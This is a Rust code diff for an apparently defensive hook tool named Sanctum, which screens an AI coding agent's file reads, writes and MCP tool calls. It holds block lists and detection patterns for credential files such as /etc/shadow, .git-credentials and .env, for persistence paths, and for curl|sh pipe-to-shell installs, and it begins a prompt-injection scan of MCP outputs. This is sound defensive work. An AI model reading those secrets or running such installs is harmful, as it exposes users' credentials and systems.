+    if let Some(canon) = &resolved_path {
+        let canonical = normalize_path(&canon.to_string_lossy());
+        if !candidate_paths.contains(&canonical) {
+            candidate_paths.push(canonical);
+        }
+    }
 
     // Block writing .pth files (Python supply chain attack vector)
-    if std::path::Path::new(&file_path)
-        .extension()
-        .is_some_and(|ext| ext.eq_ignore_ascii_case("pth"))
-    {
-        return HookOutput::block(
-            "Blocked: writing .pth files is a known supply chain attack vector\n\
-             To proceed: verify and run this command directly in your terminal (outside Claude Code)"
-                .to_owned(),
-        );
+    for cp in &candidate_paths {
+        if std::path::Path::new(cp)
+            .extension()
+            .is_some_and(|ext| ext.eq_ignore_ascii_case("pth"))
+        {
+            return HookOutput::block(
+                "Blocked: writing .pth files is a known supply chain attack vector\n\
+                 To proceed: verify and run this command directly in your terminal (outside Claude Code)"
+                    .to_owned(),
+            );
+        }
     }
 
     // Block writing sitecustomize.py or usercustomize.py (case-insensitive for macOS APFS)
     let file_path_lower = file_path.to_lowercase();
-    if file_path_lower.ends_with("sitecustomize.py")
-        || file_path_lower.ends_with("usercustomize.py")
-    {
-        return HookOutput::block(
-            "Blocked: writing sitecustomize.py/usercustomize.py is a known supply chain attack vector\n\
-             To proceed: verify and run this command directly in your terminal (outside Claude Code)"
-                .to_owned(),
-        );
+    for cp in &candidate_paths {
+        let cp_lower = cp.to_lowercase();
+        if cp_lower.ends_with("sitecustomize.py") || cp_lower.ends_with("usercustomize.py") {
+            return HookOutput::block(
+                "Blocked: writing sitecustomize.py/usercustomize.py is a known supply chain attack vector\n\
+                 To proceed: verify and run this command directly in your terminal (outside Claude Code)"
+                    .to_owned(),
+            );
+        }
+    }
+
+    // Check HIGH_RISK_WRITE_PATHS (including Sanctum self-protection, LaunchAgents, git hooks)
+    // BEFORE any Dockerfile/package `Warn` returns, case-insensitively and including relative paths!
+    for cp in &candidate_paths {
+        let cp_lower = cp.to_lowercase();
+        for pattern in HIGH_RISK_WRITE_PATHS {
+            let pat_lower = pattern.to_lowercase();
+            let rel_pat = pat_lower.trim_start_matches('/');
+            if cp_lower.contains(&pat_lower)
+                || cp_lower == rel_pat
+                || cp_lower.starts_with(&format!("{rel_pat}/"))
+            {
+                return HookOutput::block(format!(
+                    "Blocked: writing to high-risk persistence path '{file_path}' is not permitted\n\
+                     To proceed: verify and run this command directly in your terminal (outside Claude Code)"
+                ));
+            }
+        }
+        if let Some(ref full_cfg) = input.full_config {
+            for custom_p in &full_cfg.paths.protected_write.add {
+                let cp_pat = expand_home(custom_p)
+                    .replace('\\', "/")
+                    .trim_end_matches("/**")
+                    .to_lowercase();
+                if !cp_pat.is_empty() && cp_lower.contains(&cp_pat) {
+                    return HookOutput::block(format!(
+                        "Blocked: writing to custom protected path '{file_path}' (matches '{custom_p}')"
+                    ));
+                }
+            }
+        }
     }
 
     // Recursively scan ALL string values in the tool input for credentials.
-    // This catches content, new_string, old_string, AND nested operations
-    // arrays in MultiEdit format (operations: [{old_string, new_string}, ...]).
-    //
-    // Credential scanning is unconditional — defense-in-depth.
-    // The `redact_credentials` config field is intentionally NOT consulted here;
-    // pre_bash credential blocking is already unconditional, and config hardening
-    // forces the flag to true anyway.
+    // Wires live `entropy_threshold` & `entropy_min_length`, fails closed on excessive JSON nesting,
+    // and checks custom secret patterns from Policy Engine v2!
+    let mut write_warnings = Vec::new();
+    let mut write_ask: Option<String> = None;
+    let mut write_has_secret = false;
     {
+        let (ent_threshold, ent_min_len) = input.config.as_ref().map_or(
+            (DEFAULT_ENTROPY_THRESHOLD, DEFAULT_ENTROPY_MIN_LENGTH),
+            |c| (c.entropy_threshold, c.entropy_min_length),
+        );
         let allowlist: HashSet<String> = input.entropy_allowlist.iter().cloned().collect();
         let mut credential_types = Vec::new();
+        let mut depth_exceeded = false;
         let marker_context = if json_value_contains_text(
             &input.tool_input,
             crate::dummy_registry::DUMMY_SECRET_MARKER,
@@ -1881,19 +2287,107 @@ pub fn pre_write_with_configs(input: &HookInput, configs: &PackageManagerConfigs
             &input.secret_policy,
             &file_path,
             marker_context,
+            ent_threshold,
+            ent_min_len,
+            &mut depth_exceeded,
         );
+        if depth_exceeded {
+            return HookOutput::block(
+                "Blocked: tool_input JSON exceeds maximum credential scan depth (fail-closed)"
+                    .to_owned(),
+            );
+        }
         if !credential_types.is_empty() {
-            return HookOutput::block(format!(
-                "Blocked: file content contains detected credentials: {}\n\
-                 To proceed: verify and run this command directly in your terminal (outside Claude Code)",
-                credential_types.join(", ")
-            ));
+            write_has_secret = true;
+            let action = if credential_types
+                .iter()
+                .any(|kind| kind == "Known Real Secret")
+            {
+                sanctum_types::config::PolicyAction::Block
+            } else {
+                input
+                    .full_config
+                    .as_ref()
+                    .map_or(sanctum_types::config::PolicyAction::Block, |cfg| {
+                        cfg.secrets.action_on_write
+                    })
+            };
+            if let Some(block) = collect_hook_action(
+                action,
+                format!(
+                    "File content contains detected credentials: {}",
+                    credential_types.join(", ")
+                ),
+                &mut write_warnings,
+                &mut write_ask,
+            ) {
+                return block;
+            }
+        }
+    }
+
+    // Collect written content across Write (`content`), Edit (`new_string`),
+    // NotebookEdit (`new_source`), and MultiEdit (`edits`/`operations` arrays).
+    let combined_content = extract_all_write_content(&input.tool_input);
+    let content = combined_content.as_str();
+
+    // Check custom secret patterns in written content.
+    if let Some(ref full_cfg) = input.full_config {
+        for (pat_name, _, action) in crate::patterns::match_custom_secret_patterns(
+            content,
+            &full_cfg.secrets.custom_patterns,
+        ) {
+            write_has_secret = true;
+            if let Some(block) = collect_hook_action(
+                action,
+                format!("File content matches custom secret pattern '{pat_name}'"),
+                &mut write_warnings,
+                &mut write_ask,
+            ) {
+                return block;
+            }
+        }
+    }
+
+    // Policy Engine v2 universal CEL rules (`RuleScope::Write` + `RuleScope::All`).
+    if let Some(ref full_cfg) = input.full_config {
+        if !full_cfg.rules.is_empty() {
+            let workspace = std::env::current_dir()
+                .map(|p| p.to_string_lossy().to_string())
+                .unwrap_or_default();
+            let in_ws = !workspace.is_empty()
+                && resolved_path
+                    .as_ref()
+                    .is_some_and(|path| path.starts_with(&workspace));
+            let cel_ctx = crate::policy_engine::UniversalCelContext {
+                scope: sanctum_types::config::RuleScope::Write,
+                tool_name: input.tool_name.clone(),
+                harness: input.harness.clone().unwrap_or_default(),
+                workspace,
+                path: file_path.clone(),
+                paths: candidate_paths.clone(),
+                in_workspace: in_ws,
+                payload_size: i64::try_from(content.len()).unwrap_or(i64::MAX),
+                has_secret: write_has_secret,
+                ..Default::default()
+            };
+            let rule_res = crate::policy_engine::evaluate_universal_rules(full_cfg, &cel_ctx);
+            if let Some(action) = rule_res.action {
+                let msg = rule_res
+                    .message
+                    .unwrap_or_else(|| "Matched Sanctum write rule".to_owned());
+                if hook_blocks(action) {
+                    return HookOutput::block(msg);
+                } else if action == sanctum_types::config::PolicyAction::Ask {
+                    write_ask = Some(msg);
+                } else if action == sanctum_types::config::PolicyAction::Warn {
+                    write_warnings.push(msg);
+                }
+            }
         }
     }
 
     // Dockerfile safety checks (when writing Dockerfile or docker-compose files).
-    // Warns on supply chain risks: unpinned FROM images, remote ADD URLs,
-    // and curl|sh pipe-to-shell patterns in RUN instructions.
     let is_dockerfile = file_path_lower.ends_with("dockerfile")
         || file_path_lower.contains("dockerfile.")
         || file_path_lower.ends_with("docker-compose.yml")
@@ -1902,8 +2396,6 @@ pub fn pre_write_with_configs(input: &HookInput, configs: &PackageManagerConfigs
         || file_path_lower.ends_with("compose.yaml");
 
     if is_dockerfile {
-        // Read Docker config from the firewall config if available;
-        // fall back to defaults (all warnings enabled).
         let docker_cfg = input
             .config
             .as_ref()
@@ -1911,30 +2403,22 @@ pub fn pre_write_with_configs(input: &HookInput, configs: &PackageManagerConfigs
             .cloned()
             .unwrap_or_default();
 
-        let content = input
-            .tool_input
-            .get("content")
-            .or_else(|| input.tool_input.get("new_string"))
-            .and_then(serde_json::Value::as_str)
-            .unwrap_or("");
-        let mut docker_warnings = Vec::new();
-
-        // Join backslash-continuation lines before scanning so that
-        // multi-line RUN instructions (e.g. `curl ... \\\n  | sh`) are
-        // detected as a single logical line.
         let joined_content = join_dockerfile_continuations(content);
         for line in joined_content.lines() {
             let trimmed = line.trim();
             let upper = trimmed.to_uppercase();
 
-            // FROM with :latest or no tag
+            // FROM with :latest or no tag (skip `--platform=...` flags!)
             if docker_cfg.warn_latest && upper.starts_with("FROM ") {
-                let image_part = trimmed[5..].split_whitespace().next().unwrap_or("");
+                let image_part = trimmed[5..]
+                    .split_whitespace()
+                    .find(|tok| !tok.starts_with("--"))
+                    .unwrap_or("");
                 if !image_part.is_empty() && image_part != "scratch" {
                     let has_pin = (image_part.contains(':') && !image_part.ends_with(":latest"))
                         || image_part.contains('@');
                     if !has_pin {
-                        docker_warnings.push(format!(
+                        write_warnings.push(format!(
                             "Dockerfile FROM '{image_part}' is not pinned \u{2014} consider using \
                              a specific tag or digest for supply chain safety"
                         ));
@@ -1942,19 +2426,32 @@ pub fn pre_write_with_configs(input: &HookInput, configs: &PackageManagerConfigs
                 }
             }
 
-            // ADD with remote URL
+            // docker-compose `image:` directive check
+            if docker_cfg.warn_latest && trimmed.to_ascii_lowercase().starts_with("image:") {
+                let image_part = trimmed[6..].trim().trim_matches(|c| c == '"' || c == '\'');
+                if !image_part.is_empty() && !image_part.starts_with('$') {
+                    let has_pin = (image_part.contains(':') && !image_part.ends_with(":latest"))
+                        || image_part.contains('@');
+                    if !has_pin {
+                        write_warnings.push(format!(
+                            "Compose image '{image_part}' is not pinned \u{2014} consider using \
+                             a specific tag or digest for supply chain safety"
+                        ));
+                    }
+                }
+            }
+
             if docker_cfg.warn_remote_add
                 && upper.starts_with("ADD ")
                 && (trimmed.contains("http://") || trimmed.contains("https://"))
             {
-                docker_warnings.push(
+                write_warnings.push(
                     "Dockerfile ADD with remote URL detected \u{2014} consider using COPY + \
                      explicit download step for auditability"
                         .to_owned(),
                 );
             }
 
-            // RUN with pipe-to-shell (curl|sh, wget|bash) — case-insensitive
             if docker_cfg.warn_pipe_install && upper.starts_with("RUN ") {
                 let run_body_lower = trimmed[4..].to_lowercase();
                 if (run_body_lower.contains("curl") || run_body_lower.contains("wget"))
@@ -1965,7 +2462,7 @@ pub fn pre_write_with_configs(input: &HookInput, configs: &PackageManagerConfigs
                         || run_body_lower.contains("| /bin/sh")
                         || run_body_lower.contains("| /bin/bash"))
                 {
-                    docker_warnings.push(
+                    write_warnings.push(
                         "Dockerfile RUN pipes remote content to shell (curl|sh pattern) \u{2014} \
                          consider downloading, verifying checksum, then executing"
                             .to_owned(),
@@ -1973,57 +2470,97 @@ pub fn pre_write_with_configs(input: &HookInput, configs: &PackageManagerConfigs
                 }
             }
         }
-
-        if !docker_warnings.is_empty() {
-            return HookOutput::warn(docker_warnings.join("\n"));
-        }
     }
 
-    let content = input
-        .tool_input
-        .get("content")
-        .or_else(|| input.tool_input.get("new_string"))
-        .and_then(serde_json::Value::as_str)
-        .unwrap_or("");
     let check_pkg_existence = input
         .config
         .as_ref()
         .is_none_or(|cfg| cfg.check_package_existence);
-    let pkg_timeout_secs = input
-        .config
-        .as_ref()
-        .map_or(5, |cfg| (cfg.package_check_timeout_ms / 1000).max(1));
-    let checker = HttpPackageChecker::new(pkg_timeout_secs);
-    let package_file_outcome =
-        evaluate_project_file_policy(&file_path, content, configs, &checker, check_pkg_existence);
+    let checker = registry_checker(input);
+    let package_file_outcome = input.full_config.as_ref().map_or_else(
+        || {
+            evaluate_project_file_policy(
+                &file_path,
+                content,
+                configs,
+                &checker,
+                check_pkg_existence,
+            )
+        },
+        |policy| {
+            crate::package_policy::evaluate_project_file_policy_v2(
+                &file_path,
+                content,
+                configs,
+                &checker,
+                check_pkg_existence,
+                policy,
+            )
+        },
+    );
+    if let Some(ask) = package_file_outcome.ask {
+        write_ask = Some(ask);
+    }
     if let Some(message) = package_file_outcome.block {
         return HookOutput::block(message);
     }
-    if !package_file_outcome.warnings.is_empty() {
-        return HookOutput::warn(package_file_outcome.warnings.join("\n"));
-    }
+    write_warnings.extend(package_file_outcome.warnings);
 
-    // Block writes to high-risk persistence paths (SSH persistence,
-    // scheduled execution, boot persistence).
-    for pattern in HIGH_RISK_WRITE_PATHS {
-        if file_path.contains(pattern) {
-            return HookOutput::block(format!(
-                "Blocked: writing to high-risk persistence path '{file_path}' is not permitted\n\
-                 To proceed: verify and run this command directly in your terminal (outside Claude Code)"
-            ));
+    // Warn when writing to other sensitive paths (case-insensitive + relative path safe!)
+    for cp in &candidate_paths {
+        let cp_lower = cp.to_lowercase();
+        for pattern in SENSITIVE_WRITE_PATHS {
+            let pat_lower = pattern.to_lowercase();
+            let rel_pat = pat_lower.trim_start_matches('/');
+            if cp_lower.contains(&pat_lower)
+                || cp_lower == rel_pat
+                || cp_lower.starts_with(&format!("{rel_pat}/"))
+            {
+                write_warnings.push(format!(
+                    "Warning: writing to sensitive path {file_path} — verify this is intentional"
+                ));
+            }
         }
     }
 
-    // Warn when writing to other sensitive paths (shell configs, SSH config)
-    for pattern in SENSITIVE_WRITE_PATHS {
-        if file_path.contains(pattern) {
-            return HookOutput::warn(format!(
-                "Warning: writing to sensitive path {file_path} — verify this is intentional"
-            ));
-        }
+    if let Some(ask_msg) = write_ask {
+        return HookOutput::ask(ask_msg);
+    }
+    if !write_warnings.is_empty() {
+        return HookOutput::warn(write_warnings.join("\n"));
     }
 
     HookOutput::allow()
+}
+
+/// Extract written text from `content`, `new_string`, `new_source` (`NotebookEdit`),
+/// and `edits`/`operations` arrays (`MultiEdit`).
+fn extract_all_write_content(tool_input: &serde_json::Value) -> String {
+    let mut parts = Vec::new();
+    for key in ["content", "new_string", "new_source"] {
+        if let Some(s) = tool_input.get(key).and_then(serde_json::Value::as_str) {
+            if !s.is_empty() {
+                parts.push(s.to_owned());
+            }
+        }
+    }
+    for arr_key in ["edits", "operations"] {
+        if let Some(arr) = tool_input
+            .get(arr_key)
+            .and_then(serde_json::Value::as_array)
+        {
+            for item in arr {
+                for key in ["new_string", "content", "new_source"] {
+                    if let Some(s) = item.get(key).and_then(serde_json::Value::as_str) {
+                        if !s.is_empty() {
+                            parts.push(s.to_owned());
+                        }
+                    }
+                }
+            }
+        }
+    }
+    parts.join("\n")
 }
 
 /// Evaluate a pre-read hook.
@@ -2039,51 +2576,151 @@ pub fn pre_read(input: &HookInput) -> HookOutput {
     }
 
     let raw_file_path = tool_input_file_path(&input.tool_input);
-    // Normalize path to collapse /../ traversal before any matching
+    // Normalize path AND canonicalize existing symlinks so a symlink to `~/.ssh/id_rsa` or `.env` cannot bypass `pre_read`!
     let file_path = normalize_path(raw_file_path);
-
-    // Case-insensitive matching for macOS APFS (case-preserving filesystem)
-    let path_lower = file_path.to_lowercase();
-
-    // Credential file names are checked before the agent working-file carve-out
-    // so a dotenv dropped into a plugin or session directory is still blocked.
-    for pattern in SENSITIVE_READ_FILES {
-        let sensitive_lower = pattern.to_lowercase();
-        if path_lower.ends_with(&format!("/{sensitive_lower}"))
-            || path_lower == sensitive_lower
-            || path_lower.contains(&format!("{sensitive_lower}/"))
-        {
-            return HookOutput::block(format!(
-                "Blocked: reading '{file_path}' — credential files may contain secrets\n\
-                 This path is protected by Sanctum. If this access is intentional, review your security policy."
-            ));
+    let mut candidate_paths = vec![file_path.clone()];
+    let resolved_path = resolved_tool_path(raw_file_path);
+    if let Some(canon) = &resolved_path {
+        let canonical = normalize_path(&canon.to_string_lossy());
+        if !candidate_paths.contains(&canonical) {
+            candidate_paths.push(canonical);
         }
     }
 
-    // Allow the agent's own working files — session transcripts, tool results,
-    // memory, plans, skills, and plugin definitions — that live inside an
-    // otherwise blocked agent home.
-    if is_agent_working_file(&path_lower) {
-        return HookOutput::allow();
+    // Check explicit global exclusions (`paths.sensitive_read.exclude`) ONLY from trusted global config.
+    let read_exclusions: &[String] = input
+        .full_config
+        .as_ref()
+        .map_or(&[], |c| c.paths.sensitive_read.exclude.as_slice());
+    let is_explicitly_excluded = |pl: &str| -> bool {
+        read_exclusions.iter().any(|excl| {
+            let e = excl
+                .trim_start_matches("**/")
+                .trim_end_matches("/**")
+                .to_lowercase();
+            !e.is_empty() && (pl.ends_with(&e) || pl.contains(&e))
+        })
+    };
+
+    for cp in &candidate_paths {
+        let path_lower = cp.to_lowercase();
+        if is_explicitly_excluded(&path_lower) {
+            continue;
+        }
+
+        // Catch ALL `.env` variants (`.env`, `.env.*`, `.env-*`, `.env_*`) excluding template suffixes!
+        if let Some(filename) = path_lower.rsplit('/').next() {
+            let is_template = TEMPLATE_FILE_SUFFIXES
+                .iter()
+                .any(|sfx| filename.ends_with(sfx));
+            if !is_template
+                && (filename == ".env"
+                    || filename.starts_with(".env.")
+                    || filename.starts_with(".env-")
+                    || filename.starts_with(".env_"))
+            {
+                return HookOutput::block(format!(
+                    "Blocked: reading '{file_path}' — dotenv files may contain secrets\n\
+                     This path is protected by Sanctum. If this access is intentional, review your security policy."
+                ));
+            }
+        }
+
+        for pattern in SENSITIVE_READ_FILES {
+            let sensitive_lower = pattern.to_lowercase();
+            if path_lower.ends_with(&format!("/{sensitive_lower}"))
+                || path_lower == sensitive_lower
+                || path_lower.contains(&format!("{sensitive_lower}/"))
+            {
+                return HookOutput::block(format!(
+                    "Blocked: reading '{file_path}' — credential files may contain secrets\n\
+                     This path is protected by Sanctum. If this access is intentional, review your security policy."
+                ));
+            }
+        }
+
+        // Additional high-value sensitive files missed previously.
+        for extra in [
+            "/.git-credentials",
+            "/.vault-token",
+            "/.my.cnf",
+            "/.boto",
+            "/.claude.json",
+            "/.cargo/credentials.toml",
+            "/.cargo/credentials",
+            "/etc/shadow",
+        ] {
+            if path_lower.ends_with(extra) || path_lower == extra.trim_start_matches('/') {
+                return HookOutput::block(format!(
+                    "Blocked: reading '{file_path}' — credential files may contain secrets"
+                ));
+            }
+        }
+
+        // User-defined custom sensitive read paths (`paths.sensitive_read.add`).
+        if let Some(ref full_cfg) = input.full_config {
+            for custom_p in &full_cfg.paths.sensitive_read.add {
+                let cp_pat = expand_home(custom_p)
+                    .replace('\\', "/")
+                    .trim_start_matches("**/")
+                    .trim_end_matches("/**")
+                    .to_lowercase();
+                if !cp_pat.is_empty() && path_lower.contains(&cp_pat) {
+                    return HookOutput::block(format!(
+                        "Blocked: reading '{file_path}' — matches custom sensitive path '{custom_p}'"
+                    ));
+                }
+            }
+        }
+
+        if is_agent_working_file(&path_lower) {
+            continue;
+        }
+
+        for prefix in SENSITIVE_READ_PATHS {
+            let stripped = prefix.trim_start_matches('~').trim_start_matches("$HOME");
+            let stripped_lower = stripped.to_lowercase();
+            let stripped_no_slash = stripped_lower.trim_end_matches('/');
+            if path_lower.contains(&stripped_lower)
+                || path_lower.ends_with(stripped_no_slash)
+                || path_lower.starts_with(stripped_lower.trim_start_matches('/'))
+                || path_lower == stripped_no_slash.trim_start_matches('/')
+            {
+                return HookOutput::block(format!(
+                    "Blocked: reading sensitive path '{file_path}' is not permitted\n\
+                     This path is protected by Sanctum. If this access is intentional, review your security policy."
+                ));
+            }
+        }
     }
 
-    // Block reading sensitive directory paths
-    for prefix in SENSITIVE_READ_PATHS {
-        let stripped = prefix.trim_start_matches('~').trim_start_matches("$HOME");
-        let stripped_lower = stripped.to_lowercase();
-        if path_lower.contains(&stripped_lower) {
-            return HookOutput::block(format!(
-                "Blocked: reading sensitive path '{file_path}' is not permitted\n\
-                 This path is protected by Sanctum. If this access is intentional, review your security policy."
-            ));
-        }
-        // Also catch relative paths like ".ssh/id_rsa" (no leading /)
-        let relative = stripped_lower.trim_start_matches('/');
-        if path_lower.starts_with(relative) {
-            return HookOutput::block(format!(
-                "Blocked: reading sensitive path '{file_path}' is not permitted\n\
-                 This path is protected by Sanctum. If this access is intentional, review your security policy."
-            ));
+    // Policy Engine v2 universal CEL rules (`RuleScope::Read` + `RuleScope::All`).
+    if let Some(ref full_cfg) = input.full_config {
+        if !full_cfg.rules.is_empty() {
+            let workspace = std::env::current_dir()
+                .map(|p| p.to_string_lossy().to_string())
+                .unwrap_or_default();
+            let in_ws = !workspace.is_empty()
+                && resolved_path
+                    .as_ref()
+                    .is_some_and(|path| path.starts_with(&workspace));
+            let cel_ctx = crate::policy_engine::UniversalCelContext {
+                scope: sanctum_types::config::RuleScope::Read,
+                tool_name: input.tool_name.clone(),
+                harness: input.harness.clone().unwrap_or_default(),
+                workspace,
+                path: file_path,
+                paths: candidate_paths,
+                in_workspace: in_ws,
+                ..Default::default()
+            };
+            let rule_res = crate::policy_engine::evaluate_universal_rules(full_cfg, &cel_ctx);
+            if let Some(action) = rule_res.action {
+                let msg = rule_res
+                    .message
+                    .unwrap_or_else(|| "Matched Sanctum read rule".to_owned());
+                return HookOutput::from_policy_action(action, msg);
+            }
         }
     }
 
@@ -2126,6 +2763,7 @@ const fn mcp_block_explanation(reason: McpDecisionReason) -> &'static str {
 /// - **BLOCK**: The tool call matches a restricted-path policy rule.
 /// - **ALLOW**: No policy rules matched or MCP rules are empty.
 #[must_use]
+#[allow(clippy::too_many_lines)]
 pub fn pre_mcp_tool_use(input: &HookInput, audit_log: Option<&mut McpAuditLog>) -> HookOutput {
     // If hooks are explicitly disabled, allow everything.
     if let Some(ref cfg) = input.config {
@@ -2157,17 +2795,109 @@ pub fn pre_mcp_tool_use(input: &HookInput, audit_log: Option<&mut McpAuditLog>) 
     // (b) MCP tool calls are infrequent relative to bash/read/write hooks, and
     // (c) caching would require shared mutable state across hook invocations.
     // If profiling shows this is a bottleneck, consider caching the CelEvaluator.
-    let policy = McpPolicy::from_config_rules(&mcp_rules, &cel_rules);
-    let (decision, reason) =
+    let mut policy = McpPolicy::from_config_rules(&mcp_rules, &cel_rules);
+    if let Some(ref full_cfg) = input.full_config {
+        policy = policy.with_v2_config(
+            full_cfg.mcp.servers.clone(),
+            full_cfg.fail_mode.on_cel_error.is_blocking(),
+        );
+    }
+
+    // Scan MCP arguments for raw credentials before forwarding to external MCP servers!
+    let scan_mcp_secrets = input
+        .full_config
+        .as_ref()
+        .is_none_or(|c| c.mcp.scan_arguments_for_secrets);
+    let mut secret_output = HookOutput::allow();
+    let mut has_secret = false;
+    if scan_mcp_secrets {
+        let raw_args = serde_json::to_string(&input.tool_input).unwrap_or_default();
+        let allowlist: HashSet<String> = input.entropy_allowlist.iter().cloned().collect();
+        let (ent_t, ent_l) = input.config.as_ref().map_or(
+            (DEFAULT_ENTROPY_THRESHOLD, DEFAULT_ENTROPY_MIN_LENGTH),
+            |c| (c.entropy_threshold, c.entropy_min_length),
+        );
+        let (_, events) = redact_credentials_with_config(&raw_args, ent_t, ent_l, &allowlist);
+        let high_conf: Vec<&str> = events
+            .iter()
+            .filter(|e| {
+                e.credential_type != "High-Entropy Secret"
+                    && !e.credential_type.starts_with("Base64-Encoded High-Entropy")
+                    && e.credential_type != "Mixed-Script Homoglyph Warning"
+            })
+            .map(|e| e.credential_type.as_str())
+            .collect();
+        if !high_conf.is_empty() {
+            has_secret = true;
+            let action = input
+                .full_config
+                .as_ref()
+                .map_or(sanctum_types::config::PolicyAction::Block, |cfg| {
+                    cfg.secrets.action_on_mcp_args
+                });
+            secret_output = HookOutput::from_policy_action(
+                action,
+                format!(
+                    "MCP arguments contain embedded credentials ({})",
+                    high_conf.join(", ")
+                ),
+            );
+        }
+        if let Some(cfg) = &input.full_config {
+            for (name, _, action) in crate::patterns::match_custom_secret_patterns(
+                &raw_args,
+                &cfg.secrets.custom_patterns,
+            ) {
+                has_secret = true;
+                if crate::policy_engine::policy_action_to_hook_decision(action)
+                    > secret_output.decision
+                {
+                    secret_output = HookOutput::from_policy_action(
+                        action,
+                        format!("MCP arguments match custom secret pattern '{name}'"),
+                    );
+                }
+            }
+        }
+    }
+
+    let (mut decision, mut reason) =
         policy.evaluate_with_reason(&input.tool_name, &input.tool_input, default_mcp_policy);
+    // Local MCP rules restrict the trusted result. A non-matching local path rule
+    // or a matching warning must never replace a denial from the trusted policy.
+    if let Some(cfg) = &input.config {
+        let restrictions = &cfg.mcp_restrictions;
+        if !restrictions.is_empty() && decision != HookDecision::Block {
+            let mut local =
+                McpPolicy::from_config_rules(&restrictions.rules, &restrictions.cel_rules);
+            if let Some(full) = &input.full_config {
+                local = local.with_v2_config(
+                    full.mcp.servers.clone(),
+                    full.fail_mode.on_cel_error.is_blocking(),
+                );
+            }
+            let (local_decision, local_reason) = local.evaluate_with_reason(
+                &input.tool_name,
+                &input.tool_input,
+                sanctum_types::config::McpDefaultPolicy::Allow,
+            );
+            if local_decision > decision {
+                (decision, reason) = (local_decision, local_reason);
+            }
+        }
+    }
 
     let mcp_audit_enabled = input.config.as_ref().is_none_or(|cfg| cfg.mcp_audit);
 
-    let output = match decision {
+    let mut output = match decision {
         HookDecision::Block => HookOutput::block(format!(
             "Blocked: MCP tool '{}' \u{2014} {}",
             input.tool_name,
             mcp_block_explanation(reason)
+        )),
+        HookDecision::Ask => HookOutput::ask(format!(
+            "Confirm MCP tool '{}' invocation (policy requires approval)",
+            input.tool_name
         )),
         HookDecision::Warn => HookOutput::warn(format!(
             "Warning: MCP tool '{}' has no explicit policy rule",
@@ -2175,13 +2905,68 @@ pub fn pre_mcp_tool_use(input: &HookInput, audit_log: Option<&mut McpAuditLog>) 
         )),
         HookDecision::Allow => HookOutput::allow(),
     };
+    if secret_output.decision > output.decision {
+        output = secret_output;
+    }
 
-    // Record to audit log if auditing is enabled.
+    // Policy Engine v2 universal CEL rules (`RuleScope::Mcp` + `RuleScope::All`).
+    if output.decision != HookDecision::Block {
+        if let Some(ref full_cfg) = input.full_config {
+            if !full_cfg.rules.is_empty() {
+                let (srv, _) = crate::mcp::policy::extract_mcp_server_and_tool(&input.tool_name);
+                let payload_size = serde_json::to_string(&input.tool_input)
+                    .map(|s| i64::try_from(s.len()).unwrap_or(i64::MAX))
+                    .unwrap_or(0);
+                let cel_ctx = crate::policy_engine::UniversalCelContext {
+                    scope: sanctum_types::config::RuleScope::Mcp,
+                    tool_name: input.tool_name.clone(),
+                    server_name: srv.unwrap_or_default(),
+                    has_secret,
+                    workspace: std::env::current_dir()
+                        .map(|p| p.display().to_string())
+                        .unwrap_or_default(),
+                    harness: input.harness.clone().unwrap_or_default(),
+                    payload_size,
+                    ..Default::default()
+                };
+                let rule_res = crate::policy_engine::evaluate_universal_rules(full_cfg, &cel_ctx);
+                if let Some(action) = rule_res.action {
+                    let rule_decision =
+                        crate::policy_engine::policy_action_to_hook_decision(action);
+                    if rule_decision > output.decision {
+                        output = HookOutput::from_policy_action(
+                            action,
+                            rule_res
+                                .message
+                                .unwrap_or_else(|| "Matched Sanctum MCP rule".to_owned()),
+                        );
+                    }
+                }
+            }
+        }
+    }
+
+    // Record to audit log with credentials REDACTED (never persist plaintext secrets to disk!).
     if mcp_audit_enabled {
         if let Some(log) = audit_log {
+            // Audit redaction also applies when enforcement-side MCP argument scanning is disabled.
+            let custom_secret_in_audit = !scan_mcp_secrets
+                && input.full_config.as_ref().is_some_and(|cfg| {
+                    !cfg.secrets.custom_patterns.is_empty()
+                        && !crate::patterns::match_custom_secret_patterns(
+                            &input.tool_input.to_string(),
+                            &cfg.secrets.custom_patterns,
+                        )
+                        .is_empty()
+                });
+            let redacted_input = if has_secret || custom_secret_in_audit {
+                serde_json::Value::String("[REDACTED]".to_owned())
+            } else {
+                redact_json_value(&input.tool_input)
+            };
             log.record(
                 &input.tool_name,
-                input.tool_input.clone(),
+                redacted_input,
                 output.decision,
                 output.message.clone(),
             );
@@ -2189,6 +2974,25 @@ pub fn pre_mcp_tool_use(input: &HookInput, audit_log: Option<&mut McpAuditLog>) 
     }
 
     output
+}
+
+/// Redact credential patterns from any strings inside a JSON value before writing audit logs.
+fn redact_json_value(value: &serde_json::Value) -> serde_json::Value {
+    match value {
+        serde_json::Value::String(s) => {
+            let (redacted, _) = crate::redaction::redact_credentials(s);
+            serde_json::Value::String(redacted)
+        }
+        serde_json::Value::Array(arr) => {
+            serde_json::Value::Array(arr.iter().map(redact_json_value).collect())
+        }
+        serde_json::Value::Object(map) => serde_json::Value::Object(
+            map.iter()
+                .map(|(k, v)| (k.clone(), redact_json_value(v)))
+                .collect(),
+        ),
+        other => other.clone(),
+    }
 }
 
 /// Structured usage data extracted from an LLM API response.
@@ -2500,7 +3304,11 @@ fn scan_output_for_credentials(
     let output_creds: Vec<&str> = stdout_events
         .iter()
         .chain(stderr_events.iter())
-        .filter(|e| e.credential_type != "High-Entropy Secret")
+        .filter(|e| {
+            e.credential_type != "High-Entropy Secret"
+                && !e.credential_type.starts_with("Base64-Encoded High-Entropy")
+                && e.credential_type != "Mixed-Script Homoglyph Warning"
+        })
         .map(|e| e.credential_type.as_str())
         .collect();
     if !output_creds.is_empty() {
@@ -2508,6 +3316,72 @@ fn scan_output_for_credentials(
             "CREDENTIAL LEAK: command output contains {} \u{2014} review for potential exposure",
             output_creds.join(", ")
         ));
+    }
+}
+
+/// Post-tool hook for MCP tool executions (`PostToolUse` on `mcp__*`).
+///
+/// Inspects MCP tool outputs for:
+/// 1. Prompt-injection payloads (`mcp.scan_outputs_for_injection` via `detect_prompt_injection`)
+/// 2. Leaked credentials in MCP server responses
+#[must_use]
+pub fn post_mcp_tool_use(input: &HookInput) -> HookOutput {
+    if let Some(ref cfg) = input.config {
+        if !cfg.claude_hooks {
+            return HookOutput::allow();
+        }
+    }
+
+    let response_text = match &input.tool_response {
+        serde_json::Value::Null => return HookOutput::allow(),
+        serde_json::Value::String(s) => s.clone(),
+        other => other.to_string(),
+    };
+    if response_text.trim().is_empty() {
+        return HookOutput::allow();
+    }
+
+    let injection_action = input
+        .full_config
+        .as_ref()
+        .map_or(sanctum_types::config::PolicyAction::Allow, |c| {
+            c.mcp.scan_outputs_for_injection
+        });
+
